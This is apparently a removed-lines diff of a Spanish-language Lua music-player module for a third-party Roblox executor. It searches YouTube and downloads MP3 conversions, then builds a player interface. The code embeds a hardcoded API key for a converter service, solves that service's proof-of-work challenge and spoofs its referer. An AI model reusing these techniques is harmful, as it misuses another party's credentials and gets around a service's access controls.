-		end
-		local digest=function(value)
-			if nativeHash then
-				return nativeHash(value,"sha256"):lower()
-			end
-			return fn8(value)
-		end
-		local function check(job)
-			if not M.alive or not job.active or job.token~=M.playingToken then
-				error("Reproducción cancelada.",0)
-			end
-			if os.clock()>=job.deadline then
-				error("La descarga tardó demasiado. Vuelve a intentarlo.",0)
-			end
-		end
-		local function status(job,message)
-			check(job)
-			M.toast(message)
-		end
-		local function call(fn,job,seconds,message)
-			check(job)
-			local done,values=false,nil
-			local worker=task.spawn(function()
-				values=table.pack(pcall(fn))
-				done=true
-			end)
-			local deadline=math.min(job.deadline,os.clock()+seconds)
-			while not done do
-				local valid,reason=pcall(check,job)
-				if not valid or os.clock()>=deadline then
-					if worker and type(task.cancel)=="function"then
-						pcall(task.cancel,worker)
-					end
-					if not valid then
-						error(reason,0)
-					end
-					error(message or"El servidor de audio no respondió. Inténtalo de nuevo.",0)
-				end
-				task.wait(0.03)
-			end
-			check(job)
-			if not values[1]then
-				error(values[2],0)
-			end
-			return table.unpack(values,2,values.n)
-		end
-		local solve=function(salt,difficulty,job)
-			local zeros=tonumber(difficulty)
-			if type(salt)~="string"or not zeros or zeros%1~=0 or zeros<0 or zeros>6 then
-				error("El servidor envió una verificación de audio inválida.",0)
-			end
-			local prefix=string.rep("0",zeros)
-			local base,nonce=salt..":",0
-			local deadline=math.min(job.deadline,os.clock()+18)
-			local nextYield=os.clock()+0.004
-			check(job)
-			while true do
-				if digest(base..tostring(nonce)):sub(1,zeros)==prefix then
-					return tostring(nonce)
-				end
-				nonce=nonce+1
-				local now=os.clock()
-				if now>=nextYield then
-					check(job)
-					if now>=deadline then
-						error("La verificación de audio tardó demasiado. Vuelve a intentarlo.",0)
-					end
-					task.wait()
-					nextYield=os.clock()+0.004
-				end
-			end
-		end
-		local endpoint="https://p.savenow.to"
-		local apiKey="dfcb6d76f2f6a9894gjkege8a4ab232222"
-		local cachedToken,expiresAt=nil,0
-		local function headers(token,json)
-			local result={accept="application/json",["accept-language"]="es-MX,es;q=0.9,en;q=0.7",
-				referer="https://en.loader.to/"}
-			if token then
-				result.authorization="Bearer "..token
-			end
-			if json then
-				result["content-type"]="application/json"
-			end
-			return result
-		end
-		local function json(options,job)
-			options.Timeout=15
-			return call(function()
-				local response=requestData(options)
-				local body=response.Body or response.body
-				if type(body)~="string"then
-					error("El servidor de audio no devolvió datos.",0)
-				end
-				local data=HS:JSONDecode((body:gsub("^\239\187\191","")))
-				if type(data)~="table"then
-					error("Respuesta del servidor de audio inválida.",0)
-				end
-				return data
-			end,job,20)
-		end
-		local function authenticate(job)
-			if cachedToken and os.time()<expiresAt-30 then
-				return cachedToken
-			end
-			status(job,"Preparando descarga…")
-			local challenge=json({Url=endpoint.."/api/pow/challenge",Method="GET",Headers=headers()},job)
-			if challenge.salt==nil or challenge.difficulty==nil or challenge.expires_at==nil
-				or challenge.signature==nil then
-				error("El servidor no pudo preparar la descarga. Inténtalo de nuevo.",0)
-			end
-			local nonce=solve(challenge.salt,challenge.difficulty,job)
-			check(job)
-			local verified=json({
-				Url=endpoint.."/api/pow/verify",
-				Method="POST",
-				Headers=headers(nil,true),
-				Body=HS:JSONEncode({
-					salt=challenge.salt,
-					difficulty=challenge.difficulty,
-					expires_at=challenge.expires_at,
-					signature=challenge.signature,
-					nonce=nonce,
-				}),
-			},job)
-			if verified.success~=true or type(verified.token)~="string"or verified.token==""then
-				error("El servidor rechazó la verificación de audio. Vuelve a intentarlo.",0)
-			end
-			check(job)
-			cachedToken=verified.token
-			expiresAt=tonumber(verified.expires_at)or tonumber(challenge.expires_at)or os.time()+300
-			return cachedToken
-		end
-		local function links(data)
-			local result,seen={},{}
-			local function add(url)
-				if type(url)=="string"and url:match("^https?://")and not seen[url]and#result<4 then
-					result[#result+1]=url
-					seen[url]=true
-				end
-			end
-			add(data.download_url)
-			if type(data.alternative_download_urls)=="table"then
-				for _,entry in ipairs(data.alternative_download_urls)do
-					add(type(entry)=="table"and entry.url or entry)
-				end
-			end
-			return result
-		end
-		local function resolve(id,job)
-			local token=authenticate(job)
-			local authHeaders=headers(token)
-			status(job,"Preparando audio…")
-			local data=json({
-				Url=endpoint.."/api/v2/download?format=mp3&url="
-					..HS:UrlEncode("https://www.youtube.com/watch?v="..id).."&apikey="..apiKey,
-				Method="GET",
-				Headers=authHeaders,
-			},job)
-			if data.success==false then
-				cachedToken=nil
-				error("El servidor no pudo convertir esta canción. Intenta de nuevo.",0)
-			end
-			local ready=links(data)
-			if#ready>0 then
-				return ready
-			end
-			local progressURL=data.progress_url
-			if type(progressURL)=="string"and progressURL:sub(1,1)=="/"then
-				progressURL=endpoint..progressURL
-			end
-			if type(progressURL)~="string"or not progressURL:match("^https?://")then
-				error("El servidor no devolvió una descarga de audio.",0)
-			end
-			local deadline=math.min(job.deadline,os.clock()+65)
-			while os.clock()<deadline do
-				check(job)
-				data=json({Url=progressURL,Method="GET",Headers=authHeaders},job)
-				if data.success==false or data.error then
-					error("La conversión de audio falló. Intenta con otra canción.",0)
-				end
-				ready=links(data)
-				if#ready>0 then
-					return ready
-				end
-				local progress=tonumber(data.progress)
-				if progress then
-					status(job,"Convirtiendo audio · "
-						..tostring(math.max(0,math.min(99,math.floor(progress/10)))).."%")
-				else
-					status(job,"Convirtiendo audio…")
-				end
-				task.wait(1.5)
-			end
-			error("El servidor tardó demasiado en convertir el audio. Vuelve a intentarlo.",0)
-		end
-		return{resolve=resolve,call=call,check=check,status=status,digest=digest}
-	end)()
-	Music.digest=audioIO.digest
-	local function save()
-		M.saved.likedTracks={}
-		for _,t in pairs(M.tracks)do
-			if M.favorites[t.id]then
-				M.saved.likedTracks[#M.saved.likedTracks+1]={kind=t.kind,id=t.id,name=t.name,
-					artist=t.artist,url=t.url,path=t.path,saved=t.saved}
-			end
-		end
-		local favorites={}
-		for id in pairs(M.favorites)do
-			favorites[#favorites+1]=id
-		end
-		M.favoriteData[1]=M.favoriteData[1]or{Key=""}
-		M.favoriteData[1].Favorites=favorites
-		jsonWrite(SONGS.."/Internal/Data.json",M.favoriteData)
-		jsonWrite(SONGS.."/Internal/Tracks.json",M.metadata)
-		M.saved.volume=M.volume
-		M.saved.repeatMode=M.repeatMode
-		jsonWrite(SONGS.."/Internal/CleanHubMusic.json",M.saved)
-	end
-	function M.like(t)
-		M.upsert(t)
-		M.favorites[t.id]=not M.favorites[t.id]or nil
-		if M.favorites[t.id]then
-			M.metadata[t.id]={name=t.name,author=t.artist}
-		end
-		save()
-		if M.render then
-			M.render()
-		end
-	end
-	function M.toast(text)end
-	local function trackKey(t)
-		return t.kind..":"..tostring(t.id)
-	end
-	function M.upsert(t)
-		t.id=tostring(t.id)
-		t.key=trackKey(t)
-		local old=M.tracks[t.key]
-		if old then
-			for key,value in pairs(t)do
-				old[key]=value
-			end
-			return old
-		end
-		M.tracks[t.key]=t
-		return t
-	end
-	function M.scan()
-		if type(fileList)~="function"then
-			return
-		end
-		for _,folder in ipairs({
-			{"Musica",LEGACY.."/Musics",".mp3"},
-			{"Local",LEGACY.."/Local Audios",".mp3"},
-			{"Roblox",LEGACY.."/Roblox IDS",".rbx"},
-			{"Musica",SONGS.."/Musics",".mp3"},
-			{"Local",SONGS.."/Local Audios",".mp3"},
-			{"Roblox",SONGS.."/Roblox IDS",".rbx"},
-		})do
-			local ok,files=pcall(fileList,folder[2])
-			if ok and type(files)=="table"then
-				for _,path in ipairs(files)do
-					local name=tostring(path):match("[^/\\]+$")
-					if name and name:sub(-#folder[3]):lower()==folder[3]then
-						local id=name:sub(1,-#folder[3]-1)
-						if id~="LvvrO6JifEA"and id~="TAn5b0_j64s"then
-							local meta=M.metadata[id]or{}
-							M.upsert({
-								kind=meta.kind or folder[1],
-								id=meta.sourceId or id,
-								path=path,
-								url=meta.url,
-								saved=true,
-								name=meta.name or id,
-								artist=meta.author or(folder[1]=="Local"and"Audio local"or"Biblioteca"),
-							})
-						end
-					end
-				end
-			end
-		end
-	end
-	M.scan()
-	for _,t in ipairs(M.saved.imports or{})do
-		if type(t)=="table"and t.id and t.kind then
-			M.upsert(t)
-		end
-	end
-	for _,t in ipairs(M.saved.likedTracks or{})do
-		if type(t)=="table"and t.id and(t.kind=="Musica"or t.kind=="Roblox"or t.kind=="Local")then
-			M.upsert(t)
-			M.favorites[tostring(t.id)]=true
-		end
-	end
-	for id in pairs(M.favorites)do
-		local found=false
-		for _,t in pairs(M.tracks)do
-			if t.id==id then
-				found=true
-				break
-			end
-		end
-		local meta=M.metadata[id]
-		if not found and type(meta)=="table"and type(meta.name)=="string"then
-			local kind=id:match("^%d+$")and"Roblox"or(id:match("^https?://")and"Local"or"Musica")
-			M.upsert({kind=kind,id=id,name=meta.name,artist=meta.author or"",
-				url=kind=="Local"and id or nil})
-		end
-	end
-	M.sound=Instance.new("Sound")
-	M.sound.Name="CleanHubMusicSound"
-	M.sound.Volume=M.volume
-	M.sound.Parent=SoundService
-	function M.catalog()
-		local result={}
-		for _,t in pairs(M.tracks)do
-			if M.favorites[t.id]then
-				result[#result+1]=t
-			end
-		end
-		table.sort(result,function(a,b)
-			return tostring(a.name):lower()<tostring(b.name):lower()
-		end)
-		return result
-	end
-	local function validAudio(bytes)
-		if type(bytes)~="string"or#bytes<128 then
-			return false
-		end
-		local head=bytes:sub(1,128):lower():match("^%s*(.*)")or""
-		return not head:match("^[<{%[]")and not head:match("^error[:%s]")
-	end
-	local function performDownload(t,job)
-		audioIO.check(job)
-		if t.kind=="Roblox"then
-			return"rbxassetid://"..t.id
-		end
-		if t.path and exists(t.path)and type(asset)=="function"then
-			local id=audioIO.call(function()
-				return asset(t.path)
-			end,job,10)
-			if type(id)=="string"and id~=""then
-				return id
-			end
-		end
-		if type(fileWrite)~="function"or type(asset)~="function"then
-			error("Tu ejecutor no admite audio local. Usa un ID de Roblox.",0)
-		end
-		local urls=t.url and{t.url}or audioIO.resolve(t.id,job)
-		local lastError="No se pudo descargar un archivo de audio válido."
-		for _,url in ipairs(urls)do
-			audioIO.status(job,"Descargando audio…")
-			local ok,bytes=pcall(audioIO.call,function()
-				local response=requestData({Url=url,Method="GET",Timeout=20})
-				return response.Body or response.body
-			end,job,25)
-			audioIO.check(job)
-			if ok and validAudio(bytes)then
-				local safeId=t.id:gsub("[^%w_-]",""):sub(1,88)
-				local path=(t.kind=="Local"and SONGS.."/Local Audios/"or SONGS.."/Musics/")..safeId..".mp3"
-				audioIO.status(job,"Guardando audio…")
-				local wrote=audioIO.call(function()
-					return fileWrite(path,bytes)
-				end,job,10)
-				if wrote==false then
-					error("No se pudo guardar el audio en tu dispositivo.",0)
-				end
-				audioIO.status(job,"Cargando audio…")
-				local id=audioIO.call(function()
-					return asset(path)
-				end,job,10)
-				if type(id)~="string"or id==""then
-					error("Tu ejecutor no pudo abrir el audio descargado.",0)
-				end
-				audioIO.check(job)
-				t.path,t.saved=path,true
-				M.metadata[safeId]={name=t.name,author=t.artist,sourceId=t.id,kind=t.kind,url=t.url}
-				M.metadata[t.id]=M.metadata[safeId]
-				save()
-				return id
-			end
-			if not ok then
-				lastError=tostring(bytes)
-			end
-		end
-		error(lastError,0)
-	end
-	M.inflight={}
-	function M.download(t,token)
-		local key=t.key or trackKey(t)
-		local previous=M.inflight[key]
-		if type(previous)=="table"then
-			previous.active=false
-		end
-		local job={active=true,token=token or M.playingToken,deadline=os.clock()+110}
-		M.inflight[key]=job
-		local ok,result=pcall(audioIO.call,function()
-			return performDownload(t,job)
-		end,job,110)
-		job.active=false
-		if M.inflight[key]==job then
-			M.inflight[key]=nil
-		end
-		if not ok then
-			error(result,0)
-		end
-		return result
-	end
-	function M.play(t,queue)
-		if not t or not M.alive then
-			return
-		end
-		M.playingToken=M.playingToken+1
-		local token=M.playingToken
-		M.sound:Stop()
-		M.sound.SoundId=""
-		M.current,M.loading,M.lastDownloadError=t,true,nil
-		M.queue=queue or M.catalog()
-		M.toast("Cargando "..t.name.."…")
-		if M.render then
-			M.render()
-		end
-		task.spawn(function()
-			local ok,result=pcall(function()
-				local id=M.download(t,token)
-				if not M.alive or token~=M.playingToken then
-					error("Reproducción cancelada.",0)
-				end
-				M.sound.SoundId=id
-				M.sound.TimePosition=0
-				M.sound.Volume=M.volume
-				M.toast("Cargando audio…")
-				local deadline=os.clock()+15
-				while not M.sound.IsLoaded do
-					if not M.alive or token~=M.playingToken then
-						error("Reproducción cancelada.",0)
-					end
-					if os.clock()>=deadline then
-						error("El audio se descargó, pero no pudo cargarse. Vuelve a intentarlo.",0)
-					end
-					task.wait(0.05)
-				end
-				if not M.alive or token~=M.playingToken then
-					error("Reproducción cancelada.",0)
-				end
-				M.sound:Play()
-			end)
-			if not M.alive or token~=M.playingToken then
-				return
-			end
-			M.loading=false
-			if ok then
-				M.toast("")
-			else
-				M.lastDownloadError=tostring(result)
-				M.sound:Stop()
-				M.sound.SoundId=""
-				M.toast((M.lastDownloadError:gsub("^.-:%d+: ","")))
-			end
-			if M.render then
-				M.render()
-			elseif M.sync then
-				M.sync()
-			end
-		end)
-	end
-	function M.toggle()
-		if M.loading then
-			M.playingToken=M.playingToken+1
-			M.loading=false
-			M.toast("")
-			return
-		end
-		if not M.current then
-			local list=M.catalog()
-			if list[1]then
-				M.play(list[1],list)
-			else
-				M.toast("Busca una canción o agrega un audio.")
-			end
-			return
-		end
-		if M.sound.Playing then
-			M.sound:Pause()
-		elseif M.sound.SoundId~=""then
-			M.sound:Resume()
-		else
-			M.play(M.current,M.queue)
-		end
-		if M.sync then
-			M.sync()
-		end
-	end
-	function M.step(delta)
-		local queue=M.queue
-		if#queue==0 then
-			queue=M.catalog()
-		end
-		if#queue==0 then
-			return
-		end
-		local index=0
-		for i,t in ipairs(queue)do
-			if M.current and t.key==M.current.key then
-				index=i
-				break
-			end
-		end
-		local nextIndex=((index-1+delta)%#queue)+1
-		if M.shuffle and#queue>1 then
-			nextIndex=math.random(1,#queue)
-			if nextIndex==index then
-				nextIndex=index%#queue+1
-			end
-		end
-		M.play(queue[nextIndex],queue)
-	end
-	listen(M.sound.Ended,function()
-		if M.alive and M.sync then
-			M.sync()
-		end
-	end)
-	local function videoId(text)
-		return text:match("youtu%.be/([%w_-]+)")or text:match("[?&]v=([%w_-]+)")
-			or text:match("youtube%.com/shorts/([%w_-]+)")
-	end
-	function M.search(text)
-		text=text:match("^%s*(.-)%s*$")
-		if text==""then
-			return
-		end
-		M.searchToken=(M.searchToken or 0)+1
-		local token=M.searchToken
-		M.mode="search"
-		M.lastSearchError=nil
-		M.toast("Buscando…")
-		M.results={}
-		if M.render then
-			M.render()
-		end
-		task.spawn(function()
-			local ok,result=pcall(function()
-				local numeric=text:match("^%d+$")or text:match("rbxassetid://(%d+)")
-				if numeric then
-					return{{kind="Roblox",id=numeric,name="Roblox "..numeric,artist="Audio de Roblox",
-						saved=true}}
-				end
-				local id=videoId(text)
-				if text:match("^https?://")and not id then
-					return{{kind="Local",id=text,name=text:match("/([^/?]+)%.mp3")or"Audio por enlace",
-						artist="Enlace de audio",url=text,saved=true}}
-				end
-				if id then
-					local loaded,data=pcall(requestJSON,
-						"https://ymp-api.ddns.net/info?url="..HS:UrlEncode("https://youtu.be/"..id))
-					data=loaded and data or{}
-					return{{kind="Musica",id=id,name=data.Name or data.name or data.title or("YouTube "..id),
-						artist=data.Author or data.author or"YouTube"}}
-				end
-				local data=requestJSON("https://ymp-api.ddns.net/search/youtube/free/"..HS:UrlEncode(text),true)
-				local rows={}
-				for _,r in ipairs(data.results)do
-					if type(r)=="table"and r.id then
-						rows[#rows+1]={kind="Musica",id=tostring(r.id),name=r.name or r.title or tostring(r.id),
-							artist=r.author or"YouTube",duration=r.duration}
-					end
-				end
-				return rows
-			end)
-			if not M.alive or token~=M.searchToken then
-				return
-			end
-			if ok then
-				for _,t in ipairs(result)do
-					local existing=M.tracks[trackKey(t)]
-					if existing and existing.path then
-						t.path=existing.path
-						t.saved=existing.saved
-					end
-					t=M.upsert(t)
-					M.results[#M.results+1]=t
-					if t.url or t.kind=="Roblox"then
-						M.saved.imports=M.saved.imports or{}
-						local found=false
-						for _,entry in ipairs(M.saved.imports)do
-							if entry.id==t.id then
-								found=true
-								break
-							end
-						end
-						if not found then
-							M.saved.imports[#M.saved.imports+1]={kind=t.kind,id=t.id,name=t.name,
-								artist=t.artist,url=t.url,saved=true}
-						end
-					end
-				end
-				save()
-				M.toast(#M.results==0 and"No se encontraron canciones."or"")
-			else
-				M.lastSearchError=tostring(result)
-				M.toast("No se pudo conectar con el buscador. Intenta de nuevo.")
-			end
-			if M.render then
-				M.render()
-			end
-		end)
-	end
-	function M.cleanup()
-		if not M.alive then
-			return
-		end
-		M.alive=false
-		M.playingToken=M.playingToken+1
-		M.searchToken=(M.searchToken or 0)+1
-		for _,c in ipairs(M.connections)do
-			pcall(function()
-				c:Disconnect()
-			end)
-		end
-		pcall(function()
-			M.sound:Stop()
-			M.sound:Destroy()
-		end)
-		save()
-	end
-	local TweenS=TweenService
-	function uiVisual.new(class,owner,props)
-		local object=Instance.new(class)
-		for key,value in pairs(props or{})do
-			object[key]=value
-		end
-		object.Parent=owner
-		return object
-	end
-	function uiVisual.round(object,radius)
-		return uiVisual.new("UICorner",object,{CornerRadius=radius and UDim.new(0,radius)or UDim.new(1,0)})
-	end
-	function uiVisual.theme()
-		return Theme.c(255,34,51)
-	end
-	function uiVisual.isLight(c)
-		return(0.299*c.R+0.587*c.G+0.114*c.B)>0.68
-	end
-	uiVisual.themed={}
-	function uiVisual.onTheme(fn)
-		table.insert(uiVisual.themed,fn)
-		local c=uiVisual.theme()
-		pcall(fn,c,uiVisual.isLight(c))
-	end
-	function uiVisual.applyTheme()
-		local c=uiVisual.theme()
-		local light=uiVisual.isLight(c)
-		for _,fn in ipairs(uiVisual.themed)do
-			pcall(fn,c,light)
-		end
-	end
-	table.insert(Theme.cb,uiVisual.applyTheme)
-	function uiVisual.paint(icon,color)
-		if not icon then
-			return
-		end
-		for _,part in ipairs(icon:GetDescendants())do
-			if part:IsA("Frame")and part.Name=="IconPart"then
-				part.BackgroundColor3=color
-			end
-		end
-	end
-	uiVisual.settingsEq=Music.eqBars
-	function uiVisual.mountMusic(parent)
-		local new,round,paint=uiVisual.new,uiVisual.round,uiVisual.paint
-		local white,black=Color3.new(1,1,1),Color3.new(0,0,0)
-		local W,DIM=C3(245,245,248),C3(160,150,154)
-		local ICON_DARK,MUTED,PLAY_BG=C3(14,6,8),C3(88,74,78),C3(255,255,255)
-		for _,child in ipairs(parent:GetChildren())do
-			if child:IsA("UIListLayout")or child:IsA("UIPadding")then
-				child:Destroy()
-			end
-		end
-		parent.ScrollingEnabled,parent.ScrollBarThickness=false,0
-		parent.AutomaticCanvasSize,parent.CanvasSize=Enum.AutomaticSize.None,UDim2.new()
-		local function text(owner,props)
-			local t=new("TextLabel",owner,{
-				BackgroundTransparency=1,
-				BorderSizePixel=0,
-				TextColor3=W,
-				Font=Enum.Font.GothamMedium,
-				TextSize=11,
-				TextXAlignment=Enum.TextXAlignment.Left,
-				TextTruncate=Enum.TextTruncate.AtEnd,
-				ZIndex=11,
-			})
-			for k,v in pairs(props or{})do
-				t[k]=v
-			end
-			return t
-		end
-		local function hitButton(owner,props)
-			local b=new("TextButton",owner,
-				{Text="",BackgroundTransparency=1,BorderSizePixel=0,AutoButtonColor=false,ZIndex=12})
-			for k,v in pairs(props or{})do
-				b[k]=v
-			end
-			return b
-		end
-		local function pop(object)
-			local sc=object:FindFirstChildOfClass("UIScale")or new("UIScale",object,{})
-			sc.Scale=0.84
-			TweenS:Create(sc,TweenInfo.new(0.28,Enum.EasingStyle.Back,Enum.EasingDirection.Out),{Scale=1}):Play()
-		end
-		local function heartGlyph(owner,color)
-			local box=new("Frame",owner,{
-				AnchorPoint=Vector2.new(0.5,0.5),
-				Position=UDim2.fromScale(0.5,0.5),
-				Size=UDim2.fromOffset(16,16),
-				BackgroundTransparency=1,
-				ZIndex=13,
-			})
-			new("Frame",box,{
-				Name="IconPart",
-				AnchorPoint=Vector2.new(0.5,0.5),
-				Position=UDim2.fromOffset(8,10),
-				Size=UDim2.fromOffset(8,8),
-				Rotation=45,
-				BackgroundColor3=color,
-				BorderSizePixel=0,
-				ZIndex=13,
-			})
-			for _,x in ipairs({5,11})do
-				local c=new("Frame",box,{
-					Name="IconPart",
-					AnchorPoint=Vector2.new(0.5,0.5),
-					Position=UDim2.fromOffset(x,7),
-					Size=UDim2.fromOffset(8,8),
-					BackgroundColor3=color,
-					BorderSizePixel=0,
-					ZIndex=13,
-				})
-				round(c)
-			end
-			return box
-		end
-		local function skipGlyph(owner,dir)
-			local box=new("Frame",owner,{
-				AnchorPoint=Vector2.new(0.5,0.5),
-				Position=UDim2.fromScale(0.5,0.5),
-				Size=UDim2.fromOffset(16,14),
-				BackgroundTransparency=1,
-				ZIndex=13,
-			})
-			local cx=dir==1 and 5 or 11
-			for i,cy in ipairs({4,10})do
-				local bar=new("Frame",box,{
-					Name="IconPart",
-					AnchorPoint=Vector2.new(0.5,0.5),
-					Position=UDim2.fromOffset(cx,cy),
-					Size=UDim2.fromOffset(9,3),
-					Rotation=(i==1 and 45 or-45)*dir,
-					BackgroundColor3=W,
-					BorderSizePixel=0,
-					ZIndex=13,
-				})
-				round(bar)
-			end
-			local stem=new("Frame",box,{
-				Name="IconPart",
-				AnchorPoint=Vector2.new(0.5,0.5),
-				Position=UDim2.fromOffset(dir==1 and 13 or 3,7),
-				Size=UDim2.fromOffset(3,13),
-				BackgroundColor3=W,
-				BorderSizePixel=0,
-				ZIndex=13,
-			})
-			round(stem)
-			return box
-		end
-		local root=new("Frame",parent,{Name="CleanHubMusicRoot",Position=UDim2.fromOffset(4,4),
-			Size=UDim2.new(1,-8,1,-8),BackgroundTransparency=1,ZIndex=7})
-		local search=new("TextBox",root,{
-			Name="MusicSearch",
-			Position=UDim2.fromOffset(0,0),
-			Size=UDim2.new(1,-44,0,36),
-			Text="",
-			PlaceholderText="Busca una canción, enlace o ID…",
-			PlaceholderColor3=DIM,
-			TextColor3=W,
-			TextSize=11,
-			Font=Enum.Font.GothamMedium,
-			TextXAlignment=Enum.TextXAlignment.Left,
-			ClearTextOnFocus=false,
-			BackgroundColor3=C3(10,6,7),
-			BackgroundTransparency=0.12,
-			BorderSizePixel=0,
-			ZIndex=10,
-		})
-		round(search,11)
-		new("UIPadding",search,{PaddingLeft=UDim.new(0,12),PaddingRight=UDim.new(0,10)})
-		local searchStroke=new("UIStroke",search,
-			{ApplyStrokeMode=Enum.ApplyStrokeMode.Border,Thickness=1,Transparency=0.45})
-		local searchBtn=new("TextButton",root,{
-			Name="SearchButton",
-			Position=UDim2.new(1,-36,0,0),
-			Size=UDim2.fromOffset(36,36),
-			Text="",
-			BackgroundColor3=white,
-			BorderSizePixel=0,
-			AutoButtonColor=false,
-			ZIndex=10,
-		})
-		round(searchBtn,11)
-		local searchBtnGrad=new("UIGradient",searchBtn,{Rotation=45})
-		local glass=new("Frame",searchBtn,{
-			AnchorPoint=Vector2.new(0.5,0.5),
-			Position=UDim2.fromOffset(16,15),
-			Size=UDim2.fromOffset(12,12),
-			BackgroundTransparency=1,
-			ZIndex=11,
-		})
-		round(glass)
-		local glassStroke=new("UIStroke",glass,{Thickness=2.4,Transparency=0})
-		local glassHandle=new("Frame",searchBtn,{
-			AnchorPoint=Vector2.new(0.5,0.5),
-			Position=UDim2.fromOffset(23,22),
-			Size=UDim2.fromOffset(8,3),
-			Rotation=45,
-			BorderSizePixel=0,
-			ZIndex=11,
-		})
-		round(glassHandle)
-		searchBtn.Activated:Connect(function()
-			pop(searchBtn)
-			M.search(search.Text)
-		end)
-		search.FocusLost:Connect(function(enter)
-			if enter then
-				M.search(search.Text)
-			end
-		end)
-		M.searchBox=search
-		local tabBar=new("Frame",root,{
-			Name="MusicTabs",
-			Position=UDim2.fromOffset(0,44),
-			Size=UDim2.new(1,0,0,32),
-			BackgroundColor3=C3(10,6,7),
-			BackgroundTransparency=0.15,
-			BorderSizePixel=0,
-			ZIndex=9,
-		})
-		round(tabBar,11)
-		local tabStroke=new("UIStroke",tabBar,{Thickness=1,Transparency=0.55})
-		local tabPill=new("Frame",tabBar,{
-			Name="ActivePill",
-			Position=UDim2.fromOffset(3,3),
-			Size=UDim2.new(0.5,-4,1,-6),
-			BackgroundColor3=white,
-			BorderSizePixel=0,
-			ZIndex=10,
-		})
-		round(tabPill,9)
-		local tabPillGrad=new("UIGradient",tabPill,{Rotation=0})
-		local tabLabels={}
-		M.tabButtons={}
-		for index,entry in ipairs({{"search","BUSCAR"},{"likes","LIKES"}})do
-			local mode=entry[1]
-			tabLabels[mode]=text(tabBar,{
-				Position=UDim2.new((index-1)*0.5,0,0,0),
-				Size=UDim2.new(0.5,0,1,0),
-				Text=entry[2],
-				Font=Enum.Font.GothamBlack,
-				TextSize=11,
-				TextXAlignment=Enum.TextXAlignment.Center,
-				ZIndex=11,
-			})
-			local hb=hitButton(tabBar,{Name="Tab_"..mode,Position=UDim2.new((index-1)*0.5,0,0,0),
-				Size=UDim2.new(0.5,0,1,0),ZIndex=12})
-			M.tabButtons[mode]=hb
-			hb.Activated:Connect(function()
-				if M.mode==mode then
-					return
-				end
-				M.mode=mode
-				if mode=="likes"then
-					M.scan()
-				end
-				M.render()
-			end)
-		end
-		local list=new("ScrollingFrame",root,{
-			Name="Tracks",
-			Position=UDim2.fromOffset(0,84),
-			Size=UDim2.new(1,0,1,-274),
-			BackgroundTransparency=1,
-			BorderSizePixel=0,
-			ScrollBarThickness=3,
-			ScrollBarImageTransparency=0.2,
-			CanvasSize=UDim2.new(),
-			AutomaticCanvasSize=Enum.AutomaticSize.Y,
-			ScrollingDirection=Enum.ScrollingDirection.Y,
-			ClipsDescendants=true,
-			ZIndex=8,
-		})
-		new("UIListLayout",list,{SortOrder=Enum.SortOrder.LayoutOrder,Padding=UDim.new(0,6)})
-		new("UIPadding",list,{PaddingTop=UDim.new(0,1),PaddingLeft=UDim.new(0,1),PaddingRight=UDim.new(0,6),
-			PaddingBottom=UDim.new(0,4)})
-		M.list=list
-		local notice=text(root,{
-			Name="Notice",
-			Position=UDim2.new(0,0,1,-188),
-			Size=UDim2.new(1,0,0,18),
-			Text="",
-			TextSize=10,
-			TextColor3=DIM,
-			TextXAlignment=Enum.TextXAlignment.Center,
-			ZIndex=9,
-		})
-		M.notice=notice
-		local toastToken=0
-		function M.toast(message)
-			message=tostring(message or"")
-			toastToken=toastToken+1
-			local token=toastToken
-			notice.Text=message
-			notice.TextTransparency=0
-			local waiting=message:sub(-3)=="…"or message:sub(-3)=="..."
-			if message~=""and not waiting then
-				task.delay(4.5,function()
-					if token==toastToken and notice.Parent then
-						TweenS:Create(notice,TweenInfo.new(0.5),{TextTransparency=1}):Play()
-					end
-				end)
-			end
-		end
-		local dock=new("Frame",root,{
-			Name="Player",
-			Position=UDim2.new(0,0,1,-164),
-			Size=UDim2.new(1,0,0,164),
-			BackgroundColor3=C3(12,8,9),
-			BackgroundTransparency=0.06,
-			BorderSizePixel=0,
-			ZIndex=9,
-			ClipsDescendants=true,
-		})
-		round(dock,14)
-		local dockGrad=new("UIGradient",dock,{Rotation=25})
-		local dockStroke=new("UIStroke",dock,{Thickness=1.4,Transparency=0.2})
-		local dockSlashes={}
-		for i,sp in ipairs({{-70,3,0.8},{-58,9,0.88},{-46,2,0.84}})do
-			local sl=new("Frame",dock,{
-				AnchorPoint=Vector2.new(0.5,0.5),
-				Position=UDim2.new(1,sp[1],0,40),
-				Size=UDim2.fromOffset(sp[2],140),
-				Rotation=22,
-				BackgroundTransparency=sp[3],
-				BorderSizePixel=0,
-				ZIndex=9,
-			})
-			new("UIGradient",sl,{
-				Rotation=90,
-				Transparency=NumberSequence.new({
-					NumberSequenceKeypoint.new(0,1),
-					NumberSequenceKeypoint.new(0.5,0),
-					NumberSequenceKeypoint.new(1,1),
-				}),
-			})
-			dockSlashes[i]=sl
-		end
-		local disc=new("Frame",dock,{
-			Name="Disc",
-			Position=UDim2.fromOffset(12,12),
-			Size=UDim2.fromOffset(64,64),
-			BackgroundColor3=C3(8,5,6),
-			BorderSizePixel=0,
-			ZIndex=11,
-		})
-		round(disc)
-		local discStroke=new("UIStroke",disc,{Thickness=2,Transparency=0.1})
-		for _,d in ipairs({54,44,34})do
-			local groove=new("Frame",disc,{
-				AnchorPoint=Vector2.new(0.5,0.5),
-				Position=UDim2.fromScale(0.5,0.5),
-				Size=UDim2.fromOffset(d,d),
-				BackgroundTransparency=1,
-				ZIndex=12,
-			})
-			round(groove)
-			new("UIStroke",groove,{Color=C3(72,40,44),Transparency=0.5,Thickness=1})
-		end
-		local glint=new("Frame",disc,{
-			AnchorPoint=Vector2.new(0.5,0.5),
-			Position=UDim2.fromScale(0.5,0.5),
-			Size=UDim2.fromOffset(60,4),
-			Rotation=-35,
-			BackgroundColor3=white,
-			BackgroundTransparency=0.72,
-			BorderSizePixel=0,
-			ZIndex=12,
-		})
-		new("UIGradient",glint,{
-			Transparency=NumberSequence.new({
-				NumberSequenceKeypoint.new(0,1),
-				NumberSequenceKeypoint.new(0.28,0.15),
-				NumberSequenceKeypoint.new(0.5,1),
-				NumberSequenceKeypoint.new(0.72,0.15),
-				NumberSequenceKeypoint.new(1,1),
-			}),
-		})
-		local discLabel=new("Frame",disc,{
-			AnchorPoint=Vector2.new(0.5,0.5),
-			Position=UDim2.fromScale(0.5,0.5),
-			Size=UDim2.fromOffset(26,26),
-			BackgroundColor3=white,
-			BorderSizePixel=0,
-			ZIndex=13,
-		})
-		round(discLabel)
-		local discLabelGrad=new("UIGradient",discLabel,{Rotation=45})
-		local discMark=text(discLabel,{
-			Size=UDim2.fromScale(1,1),
